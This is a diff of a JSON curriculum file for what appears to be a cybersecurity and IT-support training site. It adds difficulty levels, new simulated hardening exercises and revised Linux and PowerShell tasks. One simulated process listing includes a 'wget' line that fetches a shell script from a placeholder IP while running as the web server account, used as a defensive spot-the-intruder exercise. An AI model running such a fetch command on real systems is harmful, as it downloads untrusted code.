+   "explain": "A deterrent relies on someone choosing not to try. The visitor tried. A lock would have stopped them whether or not they cared about the sign.",
+   "notes": [
+    "A deterrent can work, on someone who is put off. It failed here because it can't force the outcome.",
+    null,
+    "A sign doesn't put anything right afterwards. It warns people before they try.",
+    "A longer sign is still only a sign."
+   ],
+   "hint": "What can a sign actually do to a visitor who walks past it?"
+  },
   "next": [
    {
     "label": "NIST SP 800-53: security and privacy controls",
     "url": "https://csrc.nist.gov/pubs/sp/800/53/r5/upd1/final"
    }
   ],
-  "stage": "diagnose",
-  "visual": {
-   "why": "For each case you will name the missing control. Here are the types to choose from first.",
-   "kind": "concept",
-   "concept": {
-    "type": "cards",
-    "title": "Types of control",
-    "items": [
-     {
-      "label": "Preventive",
-      "text": "Stops it happening, like a lock",
-      "icon": "shield"
-     },
-     {
-      "label": "Deterrent",
-      "text": "Discourages it, like a warning sign",
-      "icon": "alert"
-     },
-     {
-      "label": "Detective",
-      "text": "Spots it, like an alert someone reads",
-      "icon": "eye"
-     },
-     {
-      "label": "Corrective",
-      "text": "Fixes it afterwards, like a restore",
-      "icon": "cycle"
-     },
-     {
-      "label": "Compensating",
-      "text": "A stand-in when the ideal control cannot be used",
-      "icon": "key"
-     }
-    ]
-   }
-  },
-  "why": "Most real incidents aren't clever attacks: a control was simply missing. Spotting which one is what turns a review into a fix."
+  "simplification": "A real review names the category as well as the type, and often more than one missing control. Here you pick the one type that would have made the difference."
  },
  {
   "id": "zero-day-or-known",
@@ -11677,6 +12206,7 @@
   "category": "Vulnerabilities",
   "track": "Vulnerability management",
   "minutes": 7,
+  "level": "Intermediate",
   "lesson": "zero-day",
   "title": "Zero-day, or just unpatched?",
   "skill": "Tell a true zero-day from a known, patchable vulnerability, and pick the right interim response",
@@ -11781,6 +12311,7 @@
   "category": "Vulnerabilities",
   "track": "Vulnerability management",
   "minutes": 8,
+  "level": "Beginner",
   "lesson": "vuln-management",
   "title": "Which one do you patch first?",
   "skill": "Prioritise scanner findings by real exposure and exploitation, not the CVSS number alone",
@@ -11914,6 +12445,7 @@
   "category": "Web & cloud",
   "track": "SOC",
   "minutes": 7,
+  "level": "Intermediate",
   "lesson": "supply-chain",
   "title": "Which dependency betrayed the build?",
   "skill": "Trace a supply-chain compromise through a build log and pick the vector and the fix",
@@ -12023,6 +12555,7 @@
   "category": "SOC & incident response",
   "track": "SOC",
   "minutes": 7,
+  "level": "Intermediate",
   "lesson": "nation-state",
   "title": "Patient, or smash and grab?",
   "skill": "Recognise the tradecraft that marks a patient, targeted intruder from noisy commodity crime",
@@ -12127,6 +12660,7 @@
   "category": "SOC & incident response",
   "track": "SOC",
   "minutes": 7,
+  "level": "Beginner",
   "lesson": "ddos",
   "title": "Who can actually stop this?",
   "skill": "Tell a volumetric flood from an application-layer attack, and know who can mitigate each",
@@ -12256,6 +12790,7 @@
   "category": "Web & cloud",
   "track": "SOC",
   "minutes": 7,
+  "level": "Beginner",
   "lesson": "ai-security",
   "title": "Can you trust what the AI said?",
   "skill": "Classify an AI assistant's failure (prompt injection, data disclosure, hallucination) and pick the guardrail",
@@ -12365,6 +12900,7 @@
   "category": "Vulnerabilities",
   "track": "SOC",
   "minutes": 7,
+  "level": "Intermediate",
   "lesson": "iot-ot",
   "title": "Patch the factory now?",
   "skill": "Apply OT priorities (safety and availability first) to a vulnerable industrial controller",
@@ -12479,6 +13015,7 @@
   "category": "Network security",
   "track": "Networking",
   "minutes": 7,
+  "level": "Beginner",
   "lesson": "wireless",
   "title": "Rogue AP, or just a mix-up?",
   "skill": "Read a wireless controller report and tell a real rogue or evil twin from a harmless neighbour",
@@ -12568,6 +13105,7 @@
   "category": "Network security",
   "track": "Networking",
   "minutes": 7,
+  "level": "Intermediate",
   "lesson": "network-ops",
   "title": "The change that broke everything",
   "skill": "Find the change-management failure behind an outage and decide whether to roll back",
@@ -12682,6 +13220,7 @@
   "category": "Network security",
   "track": "Networking",
   "minutes": 7,
+  "level": "Beginner",
   "lesson": "network-modern",
   "title": "Why did zero trust say no?",
   "skill": "Read a zero-trust access decision and see why 'inside the network' no longer means trusted",
@@ -12771,6 +13310,7 @@
   "category": "Cryptography",
   "track": "Foundations",
   "minutes": 7,
+  "level": "Beginner",
   "lesson": "encryption",
   "title": "'Encrypted', but readable",
   "skill": "Spot weak or fake cryptography: encoding mistaken for encryption, and unsalted fast hashes",
@@ -12878,6 +13418,7 @@
   "category": "Cryptography",
   "track": "Foundations",
   "minutes": 7,
+  "level": "Beginner",
   "lesson": "certificates",
   "title": "Why won't the browser trust it?",
   "skill": "Map a browser certificate error to its real cause and the right fix",
@@ -12968,6 +13509,7 @@
   "category": "Linux",
   "track": "Linux",
   "minutes": 7,
+  "level": "Beginner",
   "lesson": "linux",
   "title": "Who could touch this file?",
   "skill": "Read Linux permissions and logs to decide whether a change was legitimate or a weakness",
@@ -13062,6 +13604,7 @@
   "category": "Ethical hacking",
   "track": "Ethical hacking",
   "minutes": 7,
+  "level": "Beginner",
   "lesson": "osint",
   "title": "What did we leak in public?",
   "skill": "Review an organisation's public footprint and judge which exposures actually help an attacker",
@@ -13172,7 +13715,9 @@
   "category": "Network security",
   "track": "Networking",
   "minutes": 8,
+  "level": "Beginner",
   "lesson": "networking",
+  "group": "Ports and rules",
   "card": "Ports as doors: open only what the job needs",
   "skill": "Walk a corridor of port \"doors\" and open only the ones a host needs — ports as doors, so the list sticks.",
   "intro": "Every open port is an unlocked door into a machine. Read each door’s service, open only the ones the host’s job needs, and lock the rest. The doors you leave open are your attack surface.",
@@ -13292,7 +13837,9 @@
   "category": "Network security",
   "track": "Networking",
   "minutes": 8,
+  "level": "Beginner",
   "lesson": "networking",
+  "group": "Ports and rules",
   "card": "Be a packet and meet a firewall’s rules",
   "skill": "Embody a packet hitting a firewall and watch its rules decide allow or deny, top to bottom.",
   "intro": "A firewall checks every packet against its rules from the top down, and the first rule that matches decides. Become the packet, travel to the firewall, and see which rule lets you in or shuts you out.",
@@ -13381,12 +13928,45 @@
   ]
  },
  {
+  "id": "system-builder",
+  "kind": "sysbuild",
+  "category": "IT support",
+  "track": "Foundations",
+  "minutes": 10,
+  "level": "Beginner",
+  "lesson": "security-controls",
+  "safety": "sim",
+  "title": "System builder: secure a workstation",
+  "card": "Lock down accounts, services and file access",
+  "skill": "Disable an unused account, run the right services and give each person only the file access their job needs",
+  "intro": "WS-04 is being handed to an incident analyst. Switch off what isn't needed, turn on the protections, set file access by job, then test who can open what.",
+  "why": "Most workstation compromises use something left on by default: a spare account, an open service or access nobody reviewed.",
+  "simplification": "A teaching model, not Windows. Accounts are on or off, services are on or off, and file access is one of none, read, write or read and write per person. Real Windows has NTFS and share permissions, groups, inheritance and deny entries, and Remote Desktop, Defender and the firewall have many more settings. The workstation and people are fictional. Your settings are saved in this browser only."
+ },
+ {
+  "id": "security-builder",
+  "kind": "secbuild",
+  "category": "Network security",
+  "track": "Foundations",
+  "minutes": 10,
+  "level": "Beginner",
+  "lesson": "security-controls",
+  "safety": "sim",
+  "title": "Security builder: harden a public workstation",
+  "card": "Turn on the controls, then close the ports nobody needs",
+  "skill": "Layer host controls (firewall, endpoint protection, MFA, updates, logging) and allow only the inbound traffic a machine needs",
+  "intro": "EDGE-WS-04 serves a public website. Turn on the layered controls, keep HTTPS open, close Remote Desktop and file sharing to the internet, then test what gets through.",
+  "why": "Remote Desktop and SMB left open to the internet are among the commonest ways attackers get in.",
+  "simplification": "A teaching model, not Windows Defender Firewall. Each service has one inbound or outbound allow or block rule, judged on its own; there are no profiles (domain, private, public), program rules, address scopes or connection state, and the controls are simple on or off switches. Ports are the real ones (HTTPS TCP 443, RDP TCP 3389, SMB TCP 445, DNS UDP and TCP 53). The host is fictional and no traffic is sent."
+ },
+ {
   "id": "vishing-call",
   "title": "The Call",
   "kind": "vishing",
   "category": "Identity & email",
   "track": "Security",
   "minutes": 6,
+  "level": "Beginner",
   "lesson": "phishing",
   "card": "Take a scam IT support call and spot the tricks",
   "skill": "Handle a vishing call: recognise urgency, authority and secrecy, and refuse to share passwords, one-time codes or remote access.",
@@ -13510,6 +14090,7 @@
   "category": "Governance",
   "track": "Governance",
   "minutes": 10,
+  "level": "Beginner",
   "lesson": "frameworks",
   "title": "Would they pass Cyber Essentials?",
   "skill": "Check a small business against Cyber Essentials' five controls",
@@ -13652,6 +14233,7 @@
   "category": "Governance",
   "track": "Governance",
   "minutes": 10,
+  "level": "Beginner",
   "lesson": "risk",
   "matrixReveal": [
    0,
@@ -13799,6 +14381,7 @@
   "category": "Governance",
   "track": "Governance",
   "minutes": 8,
+  "level": "Beginner",
   "lesson": "law",
   "title": "Allowed or not?",
   "skill": "Apply the Computer Misuse Act and UK GDPR to real situations",
@@ -13942,6 +14525,7 @@
   "category": "Governance",
   "track": "Governance",
   "minutes": 10,
+  "level": "Intermediate",
   "lesson": "attack-models",
   "title": "Threat model a design",
   "skill": "Use STRIDE on a small design and place an attack on the kill chain",
@@ -14092,6 +14676,7 @@
   "category": "Vulnerabilities",
   "track": "Vulnerabilities",
   "minutes": 8,
+  "level": "Beginner",
   "lesson": "vuln-management",
   "title": "Who owns this laptop?",
   "skill": "Read an asset register: owners, leavers, unknown devices and safe disposal",
@@ -14206,6 +14791,7 @@
   "category": "SOC & incident response",
   "track": "SOC & incident response",
   "minutes": 8,
+  "level": "Intermediate",
   "lesson": "soc",
   "title": "Automate it, safely",
   "skill": "Judge an automated SOC playbook: speed, guard rails and what still needs a person",
@@ -14322,6 +14908,7 @@
   "category": "Linux",
   "track": "Linux",
   "minutes": 8,
+  "level": "Beginner",
   "skill": "Find the folder you are in and move into another",
   "card": "Name the folder, then go into notes",
   "intro": "You are logged in. Before you read or change anything, find out where you are.",
@@ -14426,6 +15013,7 @@
   "category": "Linux",
   "track": "Linux",
   "minutes": 6,
+  "level": "Beginner",
   "skill": "Make a folder and an empty file",
   "card": "A folder, then a file inside it",
   "intro": "The night shift left nowhere to put today's notes. Make a folder, then an empty file inside it.",
@@ -14497,6 +15085,7 @@
   "category": "Linux",
   "track": "Linux",
   "minutes": 6,
+  "level": "Beginner",
   "skill": "Print a file to the screen",
   "card": "Open the note the night shift left",
   "intro": "A note is sitting in your home folder. Read it before you change anything.",
@@ -14556,6 +15145,7 @@
   "category": "Linux",
   "track": "Linux",
   "minutes": 8,
+  "level": "Beginner",
   "skill": "Read the first and last lines of a long file",
   "card": "Compare the first five and last five lines",
   "intro": "A long log can tell you different things at each end. Use head to read the first five lines, then tail to read the last five lines of the same file.",
@@ -14649,6 +15239,7 @@
   "category": "Linux",
   "track": "Linux",
   "minutes": 8,
+  "level": "Beginner",
   "skill": "Search a log for one word",
   "card": "Keep only the lines that say Failed",
   "intro": "The log is long. You only want the lines that say the login failed.",
@@ -14721,6 +15312,7 @@
   "category": "Linux",
   "track": "Linux",
   "minutes": 6,
+  "level": "Beginner",
   "skill": "Find a file when you only know its name",
   "card": "The file is called retention.conf",
   "intro": "A note says the backup retention rule is in a file called retention.conf. It does not say which folder. Find the full path.",
@@ -14795,6 +15387,7 @@
   "category": "Linux",
   "track": "Linux",
   "minutes": 8,
+  "level": "Beginner",
   "skill": "Join two commands so the second reads the first",
   "card": "Send the matches into a counter",
   "intro": "You already know how to find the Failed lines. Now count them without counting by hand.",
@@ -14854,7 +15447,10 @@
      "piped": [
       "grep",
       "wc"
-     ]
+     ],
+     "pipedCount": 4,
+     "pipedFile": "/var/log/auth.log",
+     "pipedPattern": "Failed"
     }
    }
   ]
@@ -14867,6 +15463,7 @@
   "category": "Linux",
   "track": "Linux",
   "minutes": 10,
+  "level": "Beginner",
   "skill": "See why a script is refused, then mark it runnable",
   "card": "Make the script runnable, then run it",
   "intro": "The backup script is in your home folder. Running it is refused. Find out why, fix it, and run it.",
@@ -14932,6 +15529,7 @@
   "category": "Python",
   "track": "Python",
   "minutes": 8,
+  "level": "Beginner",
   "skill": "Read a short Python script and run it",
   "card": "Read it first, then run it",
   "intro": "Someone left a Python script in your home folder. Read it, then run it with python3. Do not run a script you have not read.",
@@ -15009,6 +15607,7 @@
   "category": "Python",
   "track": "Python",
   "minutes": 10,
+  "level": "Beginner",
   "skill": "Run a Python script that reads a log",
   "card": "Run the script that counts Failed lines",
   "intro": "count.py reads the auth log and prints how many lines contain Failed. Read it, then run it.",
@@ -15102,6 +15701,7 @@
   "category": "Linux",
   "track": "Linux",
   "minutes": 8,
+  "level": "Beginner",
   "skill": "Take read permission away from everyone else",
   "card": "The pay file is readable by the whole server",
   "intro": "secret.txt is your pay note. Anyone on this server can open it. Stop that.",
@@ -15164,6 +15764,7 @@
   "category": "Linux",
   "track": "Linux",
   "minutes": 8,
+  "level": "Beginner",
   "skill": "List processes and keep the one that should not be there",
   "card": "One process is fetching a file you did not ask for",
   "intro": "Something on this machine is downloading a file. Find that process and show only its line.",
@@ -15175,7 +15776,7 @@
    "USER         PID %CPU %MEM    VSZ   RSS TTY      STAT START   TIME COMMAND",
    "root           1  0.0  0.1  16840  2048 ?        Ss   Oct14   0:01 /sbin/init",
    "root         640  0.0  0.1  12300  1800 ?        Ss   Oct14   0:00 /usr/sbin/sshd",
-   "analyst     2104  0.1  0.2  14880  4096 ?        S    02:21   0:00 wget http://203.0.113.45/x.sh",
+   "www-data    1312  0.1  0.2  14880  4096 ?        S    02:21   0:00 wget http://203.0.113.45/x.sh",
    "analyst     1450  0.0  0.1  14820  3200 pts/0    Ss   08:47   0:00 -bash"
   ],
   "fs": {
@@ -15198,16 +15799,16 @@
   "tasks": [
    {
     "id": "odd",
-    "text": "One process is fetching a file from the internet. Show only that line.",
-    "hint": "ps aux | grep wget",
-    "nudge": "List what is running, then keep the line that is fetching a file.",
-    "why": "ps shows what the machine is doing now. A download you did not start is the line to keep.",
+    "text": "Show the wget process, but filter out the grep command itself.",
+    "hint": "ps aux | grep wget | grep -v grep",
+    "nudge": "List processes, keep the wget line, then remove any line containing grep. grep can appear in its own process list.",
+    "why": "ps shows the processes running now. The search command can appear in its own results, so filter that line out before deciding which process is downloading the file.",
     "walk": [
      [
       "web-01",
       "pc",
-      "ps aux | grep wget",
-      "ps lists the processes. grep keeps the one that is fetching a file."
+      "ps aux | grep wget | grep -v grep",
+      "ps lists processes; the first grep keeps wget, and the second removes the grep command itself. The download runs as www-data, the web server's account, in the night."
      ]
     ],
     "check": {
@@ -15224,6 +15825,7 @@
   "category": "Python",
   "track": "Python",
   "minutes": 10,
+  "level": "Beginner",
   "skill": "Change one sentence in a script, then run it",
   "card": "The sentence is wrong. Change it, then run it",
   "intro": "hello.py says the backup did not run. The backup finished. Change that sentence, then run the script.",
@@ -15325,6 +15927,7 @@
   "category": "Python",
   "track": "Python",
   "minutes": 8,
+  "level": "Beginner",
   "skill": "Change the word an if is looking for, then run it",
   "card": "The if is looking for the wrong word",
   "intro": "gate.py only prints when the word it is looking for is in the line. Right now it is looking for the wrong word. Read it, change that word, then run it.",
@@ -15426,6 +16029,7 @@
   "category": "Python",
   "track": "Python",
   "minutes": 15,
+  "level": "Beginner",
   "skill": "Type a short Python script and run it",
   "card": "The file is empty. You type the script",
   "intro": "accepted.py is empty. Nothing is filled in for you. The log is /var/log/auth.log. Write a script that prints how many lines contain Accepted, save it, then run it.",
@@ -15515,6 +16119,7 @@
   "category": "Python",
   "track": "Python",
   "minutes": 8,
+  "level": "Beginner",
   "skill": "See both results of an if",
   "card": "One word if it matches, another if it does not",
   "intro": "branch.py prints blocked when the word is in the line, and clear when it is not. Read it, run it, then change the word so you get the other result.",
@@ -15637,6 +16242,7 @@
   "category": "Linux",
   "track": "Linux",
   "minutes": 4,
+  "level": "Beginner",
   "skill": "Delete a file",
   "card": "The old note is in the way",
   "intro": "old.txt is an old handover. Remove it. This is one extra task, not a new path.",
@@ -15702,6 +16308,7 @@
   "category": "Python",
   "track": "Python",
   "minutes": 6,
+  "level": "Beginner",
   "skill": "Make the other branch run",
   "card": "The line matches. Make it not match",
   "intro": "status.py prints in when the line is an accepted login, and out when it is not. The line is accepted. Change it so the other word prints. One extra task, not a new path.",
@@ -15785,6 +16392,7 @@
   "category": "Windows",
   "track": "Windows",
   "minutes": 6,
+  "level": "Beginner",
   "skill": "Print the folder and list its names",
   "card": "The folder, then the names in it",
   "intro": "Before you open or change anything, find out which folder you're in and what's in it. Everything you type acts on that folder.",
@@ -15860,6 +16468,7 @@
   "category": "Windows",
   "track": "Windows",
   "minutes": 5,
+  "level": "Beginner",
   "skill": "Print a file",
   "card": "Open the ticket",
   "intro": "ticket.txt is the job. Print it to the screen. Reading a file never changes it, so it's always a safe first step.",
@@ -15912,6 +16521,7 @@
   "category": "Windows",
   "track": "Windows",
   "minutes": 5,
+  "level": "Beginner",
   "skill": "Make a folder",
   "card": "A folder called Notes",
   "intro": "The ticket needs somewhere to keep notes. Make a folder called Notes, so the work stays together.",
@@ -15960,6 +16570,7 @@
   "category": "Windows",
   "track": "Windows",
   "minutes": 5,
+  "level": "Beginner",
   "skill": "Delete a file",
   "card": "old.txt is finished",
   "intro": "old.txt is a finished ticket. Remove it. del is final: nothing goes to the Recycle Bin.",
@@ -16015,6 +16626,7 @@
   "category": "Windows",
   "track": "Windows",
   "minutes": 5,
+  "level": "Beginner",
   "skill": "Read the PC's address",
   "card": "What address is this PC using?",
   "intro": "The PC can't reach the printer. Before blaming the printer, read the address and gateway this PC is using.",
@@ -16065,6 +16677,7 @@
   "category": "Windows",
   "track": "Windows",
   "minutes": 6,
+  "level": "Beginner",
   "skill": "Find one word in a file",
   "card": "Which line says offline?",
   "intro": "ticket.txt has three lines. Find the one that says offline, without reading the whole file.",
@@ -16120,6 +16733,7 @@
   "category": "Windows",
   "track": "Windows",
   "minutes": 5,
+  "level": "Beginner",
   "skill": "Copy a file into a folder",
   "card": "Keep a copy in Notes",
   "intro": "Notes is ready. Copy ticket.txt into it, so you can work on the copy and leave the original where it is.",
@@ -16175,6 +16789,7 @@
   "category": "Windows",
   "track": "Windows",
   "minutes": 5,
+  "level": "Beginner",
   "skill": "Change folder, then list it",
   "card": "Move into Notes and see the copy",
   "intro": "The copy is in Notes. Go into that folder, then list what is there to check the copy arrived.",
@@ -16251,6 +16866,7 @@
   "category": "Windows",
   "track": "Windows",
   "minutes": 4,
+  "level": "Beginner",
   "skill": "Find a different word",
   "card": "The scanner, not the printer",
   "intro": "You already found the offline printer. This ticket also names a scanner that is fine. Find that line. One extra task, not a new path.",
@@ -16306,6 +16922,7 @@
   "category": "Python",
   "track": "Python",
   "minutes": 8,
+  "level": "Beginner",
   "skill": "Test the whole value, not a piece of it",
   "card": "do is not the same as down",
   "intro": "status is the word down. match.py asks if it is exactly do. A piece of the word is not the whole word. Read it, run it, then change the test so it asks for the whole word.",
@@ -16428,6 +17045,7 @@
   "category": "Linux",
   "track": "Linux",
   "minutes": 4,
+  "level": "Beginner",
   "skill": "Print the user you are",
   "card": "Which account is this?",
   "intro": "Before you change a file, check which account this prompt is using.",
@@ -16483,6 +17101,7 @@
   "category": "Linux",
   "track": "Linux",
   "minutes": 5,
+  "level": "Beginner",
   "skill": "Count the lines in a file",
   "card": "How long is the queue?",
   "intro": "queue.txt is a list of jobs. Count the lines. Do not print the list.",
@@ -16545,6 +17164,7 @@
   "category": "Linux",
   "track": "Linux",
   "minutes": 5,
+  "level": "Beginner",
   "skill": "Sort the lines of a file",
   "card": "The names are out of order",
   "intro": "names.txt is a list of accounts, not in order. Print them in order. Do not change the file.",
@@ -16604,6 +17224,7 @@
   "category": "Linux",
   "track": "Linux",
   "minutes": 6,
+  "level": "Beginner",
   "skill": "Keep one column of a file",
   "card": "The address is the first word",
   "intro": "Each line of hosts.txt is an address, then a name. Print only the addresses.",
@@ -16663,6 +17284,7 @@
   "category": "Linux",
   "track": "Linux",
   "minutes": 5,
+  "level": "Beginner",
   "skill": "Copy a file into a folder",
   "card": "The original stays where it is",
   "intro": "handover.txt should also live in the keep folder. Copy it. Leave the original.",
@@ -16730,6 +17352,7 @@
   "category": "Linux",
   "track": "Linux",
   "minutes": 5,
+  "level": "Beginner",
   "skill": "Rename a file",
   "card": "draft.txt should be final.txt",
   "intro": "The note is finished. Rename draft.txt to final.txt. There will be no draft.txt afterwards.",
@@ -16792,6 +17415,7 @@
   "category": "Python",
   "track": "Python",
   "minutes": 8,
+  "level": "Beginner",
   "skill": "Test that a value is different",
   "card": "Same word, so the test fails",
   "intro": "status is down. differ.py asks if it is not down, which it is, so the else runs. Change the test so it asks if status is not up.",
@@ -16914,6 +17538,7 @@
   "category": "Windows",
   "track": "Windows",
   "minutes": 4,
+  "level": "Beginner",
   "skill": "Print the account you are using",
   "card": "Which account is this prompt?",
   "intro": "Before you change a file, check which account this prompt is using. Mistakes made as the wrong account are hard to trace.",
@@ -16964,6 +17589,7 @@
   "category": "Windows",
   "track": "Windows",
   "minutes": 4,
+  "level": "Beginner",
   "skill": "Print a line you typed",
   "card": "Say which desk is free",
   "intro": "The board needs one line: Desk 4 is free. Print that line. echo is how scripts tell people what they're doing.",
@@ -17012,6 +17638,7 @@
   "category": "Windows",
   "track": "Windows",
   "minutes": 4,
+  "level": "Beginner",
   "skill": "Print the computer's name",
   "card": "What is this PC called?",
   "intro": "The ticket asks for the name of this PC, not its address. Names are what support tickets and logs use.",
@@ -17062,6 +17689,7 @@
   "category": "Windows",
   "track": "Windows",
   "minutes": 5,
+  "level": "Beginner",
   "skill": "Rename a file",
   "card": "old.txt should be done.txt",
   "intro": "The ticket is finished. Rename old.txt to done.txt, so anyone looking can tell it's done.",
@@ -17118,6 +17746,7 @@
   "category": "Windows",
   "track": "Windows",
   "minutes": 5,
+  "level": "Beginner",
   "skill": "Read the current location with Get-Location",
   "card": "Find the folder your PowerShell session is working in.",
   "intro": "Every PowerShell command acts on the current location unless you name another. Check where you are first, so nothing lands in the wrong folder.",
@@ -17169,6 +17798,7 @@
   "category": "Windows",
   "track": "Windows",
   "minutes": 5,
+  "level": "Beginner",
   "skill": "Use Get-ChildItem to inspect a folder",
   "card": "List what is in the current folder before opening a file.",
   "intro": "Look before you touch: listing a folder shows what's there, what's a folder (d-----) and how big each file is.",
@@ -17224,6 +17854,7 @@
   "category": "Windows",
   "track": "Windows",
   "minutes": 5,
+  "level": "Beginner",
   "skill": "Use Get-Content to read a text file",
   "card": "Read the support ticket from the PowerShell prompt.",
   "intro": "Read the support ticket from the PowerShell prompt. Reading never changes a file, so it's the safe first step with anything you're given.",
@@ -17277,6 +17908,7 @@
   "category": "Windows",
   "track": "Windows",
   "minutes": 5,
+  "level": "Beginner",
   "skill": "Use New-Item to create a directory",
   "card": "Keep the files for one support ticket together in a new place.",
   "intro": "Create a folder to keep the work for this ticket together. PowerShell makes files and folders with one cmdlet, New-Item; -ItemType says which.",
@@ -17326,6 +17958,7 @@
   "category": "Windows",
   "track": "Windows",
   "minutes": 5,
+  "level": "Beginner",
   "skill": "Use Get-NetIPConfiguration to inspect network adapters",
   "card": "Find the PC's IPv4 address and default gateway.",
   "intro": "A PC with the wrong address or gateway can't reach anything. Find this PC's IPv4 address and default gateway before blaming the network.",
@@ -17378,6 +18011,7 @@
   "category": "Windows",
   "track": "Windows",
   "minutes": 5,
+  "level": "Beginner",
   "skill": "Use Select-String to find matching lines",
   "card": "Find the line in the ticket that reports the printer is offline.",
   "intro": "Searching a file beats reading it all. Find the line in the ticket that says the printer is offline.",
@@ -17434,6 +18068,7 @@
   "category": "Windows",
   "track": "Windows",
   "minutes": 5,
+  "level": "Beginner",
   "skill": "Use Get-Process to inspect running applications",
   "card": "Check which processes are running on this fictional workstation.",
   "intro": "A slow or infected PC often shows it in its running processes. List them to see what's using the processor.",
@@ -17485,6 +18120,7 @@
   "category": "Windows",
   "track": "Windows",
   "minutes": 5,
+  "level": "Beginner",
   "skill": "Use Get-Service to inspect service status",
   "card": "Check the status of Windows services on the workstation.",
   "intro": "Services run in the background, apart from the apps you open. Printing needs one. Check which services are running and which have stopped.",
@@ -17536,6 +18172,7 @@
   "category": "Windows",
   "track": "Windows",
   "minutes": 5,
+  "level": "Beginner",
   "skill": "Use Copy-Item with -Path and -Destination",
   "card": "Keep a copy of the support ticket in the Notes folder.",
   "intro": "Keep a copy of the support ticket in the Notes folder before you work on it. The original stays where it was.",
@@ -17592,6 +18229,7 @@
   "category": "Windows",
   "track": "Windows",
   "minutes": 5,
+  "level": "Beginner",
   "skill": "Use Rename-Item with -NewName",
   "card": "Rename the completed ticket from old.txt to done.txt.",
   "intro": "The ticket's done, so rename old.txt to done.txt. Renaming keeps the file where it is and changes only its name.",
@@ -17648,6 +18286,7 @@
   "category": "Windows",
   "track": "Windows",
   "minutes": 7,
+  "level": "Beginner",
   "skill": "Filter process objects by a property",
   "card": "Keep only processes using more than 10 CPU seconds",
   "intro": "PowerShell passes objects, not text, between commands. Filter processes by their CPU property instead of searching for words.",
@@ -17701,6 +18340,7 @@
   "category": "Windows",
   "track": "Windows",
   "minutes": 6,
+  "level": "Beginner",
   "skill": "Use Get-ComputerInfo to identify the Windows version and device",
   "card": "Collect basic operating-system and device information before troubleshooting.",
   "intro": "Before changing a PC, note what it is: its name, Windows edition and whether it's 64-bit. Support tickets need these.",
@@ -17752,6 +18392,7 @@
   "category": "Windows",
   "track": "Windows",
   "minutes": 6,
+  "level": "Beginner",
   "skill": "Use Get-LocalUser to inspect local Windows accounts",
   "card": "Check which local accounts exist and whether they are enabled.",
   "intro": "An account nobody expects is a warning sign. Check which local accounts exist and which are switched on.",
@@ -17802,10 +18443,11 @@
   "shell": "powershell",
   "category": "Windows",
   "track": "Windows",
-  "minutes": 6,
+  "minutes": 7,
+  "level": "Beginner",
   "skill": "Use Get-WinEvent to inspect recent System events",
   "card": "Review a small set of recent system events as a first troubleshooting step.",
-  "intro": "When something stopped working, the System log usually says when. Read the five newest events to build a timeline.",
+  "intro": "Printing has stopped. Check the Print Spooler service, then inspect the System event log to establish when it stopped. Use both sources before deciding what happened.",
   "simplification": "Simulates Windows PowerShell 5.1 on Windows 11 with a small fictional file system (dates in UK format). It never runs commands on your computer or queries a real Windows machine. Output is trimmed where the real command prints much more, and it says so.",
   "user": "analyst",
   "host": "PC-04",
@@ -17824,24 +18466,31 @@
   "tasks": [
    {
     "id": "events",
-    "text": "Show the five most recent System log events.",
+    "text": "Check the Print Spooler service status. Then read the five newest System events and use the timestamps to build a short fault timeline.",
     "hint": "Get-WinEvent -LogName System -MaxEvents 5",
-    "nudge": "Choose the event-log cmdlet, then specify the log and number of records.",
-    "why": "Windows records service, driver and system events. Event logs help build a timeline when diagnosing faults.",
+    "nudge": "Start with Get-Service to check the service. Then use Get-WinEvent with -LogName System and -MaxEvents 5 to inspect the recent timeline.",
+    "why": "A stopped service tells you the current state; the event log adds timing and surrounding system events. Correlating both is more useful than treating either output as a complete diagnosis.",
     "walk": [
      [
       "PC-04",
       "pc",
+      "Get-Service -Name Spooler",
+      "Shows the Print Spooler service is Stopped. This is the current state, not yet the cause or time of failure."
+     ],
+     [
+      "PC-04",
+      "pc",
       "Get-WinEvent -LogName System -MaxEvents 5",
-      "Returns five fictional System events with IDs and messages."
+      "Shows the recent System events. Compare their timestamps with the service status to build the timeline."
      ]
     ],
     "check": {
      "ran": [
+      "Get-Service",
       "Get-WinEvent"
      ]
     },
-    "found": "The PC restarted at 08:29 (event log stopped, then started). At 08:39 the Print Spooler stopped: that's when printing broke."
+    "found": "The Spooler service is Stopped. The System log shows the PC restarted at 08:29 and the Print Spooler stopped at 08:39. The two sources agree on the fault and when it began; they do not, by themselves, prove why the service stopped."
    }
   ]
  },
@@ -17854,6 +18503,7 @@
   "category": "Windows",
   "track": "Windows",
   "minutes": 6,
+  "level": "Beginner",
   "skill": "Use Get-MpComputerStatus to review antivirus protection",
   "card": "Check whether the workstation's antivirus and real-time protection are enabled.",
   "intro": "Don't assume the antivirus is working: ask it. Check that Microsoft Defender's protection is switched on and up to date.",
@@ -17905,6 +18555,7 @@
   "category": "Windows",
   "track": "Windows",
   "minutes": 6,
+  "level": "Beginner",
   "skill": "Use Get-NetFirewallProfile to inspect firewall profiles",
   "card": "Review the Domain, Private and Public firewall profiles.",
   "intro": "Windows has three firewall profiles, chosen by the kind of network. Check each is switched on before blaming the firewall, or ruling it out.",
@@ -17955,6 +18606,7 @@
   "category": "Windows",
   "track": "Windows",
   "minutes": 7,
+  "level": "Beginner",
   "skill": "Recognise how the same job looks in CMD and PowerShell",
   "card": "Compare the two Windows shells. CMD commonly passes text between commands; PowerShell can pass structured objects and filter named properties through a pipeline.",
   "intro": "Windows Terminal is the application that can open different shells. CMD is the older Command Prompt and uses commands such as dir, type and findstr. PowerShell uses cmdlets such as Get-ChildItem, Get-Content and Select-String. Common equivalents are dir ↔ Get-ChildItem (list items), type ↔ Get-Content (read a file), findstr ↔ Select-String (search text), and ipconfig ↔ Get-NetIPConfiguration (inspect networking). They solve similar jobs but are not always exact one-for-one replacements. The biggest difference: CMD commonly passes text between commands; PowerShell can pass structured objects with named properties, so another command can filter data such as a process's CPU value directly.",
@@ -18012,6 +18664,7 @@
   "category": "IT support",
   "track": "IT support",
   "minutes": 6,
+  "level": "Beginner",
   "title": "No picture: find the faulty part",
   "card": "Power on, fans spin, screen stays black",
   "skill": "Use what a computer is telling you to choose which part to check first",
@@ -18110,6 +18763,7 @@
   "category": "IT support",
   "track": "IT support",
   "minutes": 6,
+  "level": "Beginner",
   "title": "Press power: what each part does at start-up",
   "card": "Unplug one part, press power, read the signs",
   "skill": "Link each start-up symptom to the part that causes it",
@@ -18201,6 +18855,7 @@
   "category": "IT support",
   "track": "IT support",
   "minutes": 8,
+  "level": "Beginner",
   "lesson": "computer-anatomy",
   "stage": "diagnose",
   "title": "The print room queue",
@@ -18382,6 +19037,7 @@
   "category": "IT support",
   "track": "IT support",
